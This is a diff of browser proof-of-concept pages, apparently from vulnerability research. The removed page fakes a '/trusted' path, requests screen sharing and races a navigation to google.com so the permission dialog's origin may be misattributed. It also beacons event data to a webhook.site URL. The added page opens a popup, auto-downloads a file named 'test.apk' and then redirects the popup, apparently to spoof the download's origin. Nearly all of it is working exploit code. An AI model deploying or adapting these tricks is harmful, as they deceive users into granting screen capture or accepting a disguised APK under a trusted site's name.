@@ -1,186 +1,38 @@
-<!doctype html>
+<!DOCTYPE html>
 <html>
 <head>
-<meta charset="utf-8">
-<title>Screen Share Origin Desync PoC</title>
-<meta name="viewport" content="width=device-width, initial-scale=1">
-
-<style>
-body {
-  margin: 0;
-  font-family: -apple-system, BlinkMacSystemFont, system-ui;
-  background: #f5f5f7;
-}
-button {
-  font-size: 15px;
-  padding: 10px 14px;
-  border-radius: 10px;
-  border: none;
-  background: #007aff;
-  color: #fff;
-}
-#panel {
-  display: none;
-  max-width: 420px;
-  margin: 80px auto;
-  background: #fff;
-  padding: 24px;
-  border-radius: 16px;
-  box-shadow: 0 20px 60px rgba(0,0,0,.2);
-  text-align: center;
-}
-video {
-  width: 100%;
-  max-height: 240px;
-  margin-top: 14px;
-  border-radius: 10px;
-  background: #000;
-  display: none;
-}
-.notice {
-  margin-top: 14px;
-  font-size: 13px;
-  color: #b00020;
-}
-</style>
+  <title>Download Test</title>
 </head>
-
 <body>
 
-<div style="text-align:center; margin-top:60px;">
-  <button id="trigger">Start PoC</button>
-</div>
-
-<div id="panel">
-  <h2>Share Screen</h2>
-  <p>Tap the button below to request Screen Share permission.</p>
-
-  <button onclick="getScreenShare()">Share Screen</button>
-  <button onclick="stopScreenShare()" style="background:#555; margin-left:6px;">Stop</button>
-  <p id="output">Screen Share: -</p>
-  <video id="preview" autoplay playsinline muted></video>
-
-  <div class="notice">
-    Demo only — observe origin shown in screen share picker/dialog
-  </div>
-</div>
+<h3>Download Test</h3>
+<button onclick="startTest()">Start</button>
 
 <script>
-const LOG_ENDPOINT = "https://webhook.site/9de41a71-f12f-4d4c-8fe4-6a3a787c0750";
+function startTest() {
+  // buka popup (user gesture)
+  let w = window.open("about:blank", "_blank");
 
-/* 🔥 CORS-proof forensic logger */
-function logEvent(type, extra = {}) {
-  const data = {
-    type,
-    ts: performance.now().toFixed(3),
-    epoch: Date.now(),
-    url: location.href,
-    origin: location.origin,
-    visibility: document.visibilityState,
-    readyState: document.readyState,
-    ...extra
-  };
+  // trigger 1 download saja (data URL)
+  const a = document.createElement('a');
+  a.href = 'google:text/plain;charset=utf-8,hello_world';
+  a.download = 'test.apk';
+  document.body.appendChild(a);
+  a.click();
+  document.body.removeChild(a);
 
-  const params = new URLSearchParams(data).toString();
+  console.log("Download triggered from:", location.origin);
 
-  // Image beacon → tidak kena CORS & tetap terkirim saat navigation
-  new Image().src = `${LOG_ENDPOINT}?${params}`;
-}
-
-const panel   = document.getElementById('panel');
-const trigger = document.getElementById('trigger');
-const output  = document.getElementById('output');
-const preview = document.getElementById('preview');
-
-let activeStream = null;
-
-function stopScreenShare(reason = "manual") {
-  if (activeStream) {
-    activeStream.getTracks().forEach(track => track.stop());
-    activeStream = null;
-    preview.srcObject = null;
-    preview.style.display = 'none';
-    output.textContent = `Screen Share: stopped (${reason})`;
-    logEvent("screenshare_stopped", { reason });
-  }
-}
-
-async function getScreenShare() {
-  if (!navigator.mediaDevices || !navigator.mediaDevices.getDisplayMedia) {
-    output.textContent = 'getDisplayMedia unavailable';
-    logEvent("screenshare_unavailable");
-    return;
-  }
-
-  logEvent("screenshare_requested");
-
-  try {
-    const stream = await navigator.mediaDevices.getDisplayMedia({
-      video: true,
-      audio: false
-    });
-
-    stopScreenShare("replaced");
-    activeStream = stream;
-    preview.srcObject = stream;
-    preview.style.display = 'block';
-
-    const videoTrack = stream.getVideoTracks()[0];
-    const settings = videoTrack && videoTrack.getSettings ? videoTrack.getSettings() : {};
-
-    logEvent("screenshare_success", {
-      trackLabel: videoTrack ? videoTrack.label : 'screen',
-      trackState: videoTrack ? videoTrack.readyState : 'unknown',
-      displaySurface: settings.displaySurface || 'unknown'
-    });
-
-    output.textContent = `Sharing (${settings.displaySurface || 'screen'}): ${videoTrack ? videoTrack.label : 'active'}`;
-
-    if (videoTrack) {
-      videoTrack.onended = () => {
-        stopScreenShare("track_ended");
-      };
+  // setelah itu baru redirect popup
+  setTimeout(() => {
+    try {
+      w.location.href = "https://google.com";
+      console.log("Popup navigated");
+    } catch(e){
+      console.log(e);
     }
-  } catch (err) {
-    logEvent("screenshare_error", {
-      name: err.name,
-      message: err.message
-    });
-
-    output.textContent = `Error: ${err.name || 'Permission denied'}`;
-  }
+  }, 1000);
 }
-
-/* Step 1: URL manipulation */
-trigger.onclick = () => {
-  logEvent("poc_started");
-
-  history.pushState({}, '', '/trusted');
-  logEvent("pushstate_done", { newPath: location.pathname });
-
-  panel.style.display = 'block';
-};
-
-/* Step 2: Navigation race */
-window.addEventListener('pageshow', () => {
-  logEvent("pageshow");
-
-  requestAnimationFrame(() => {
-    requestAnimationFrame(() => {
-      setTimeout(() => {
-        logEvent("navigation_triggered", {
-          target: "https://google.com:9090"
-        });
-
-        location.href = 'https://google.com:9090';
-      }, 80);
-    });
-  });
-});
-
-window.addEventListener('pagehide', () => {
-  logEvent("pagehide", { hasActiveStream: Boolean(activeStream) });
-});
 </script>
 
 </body>
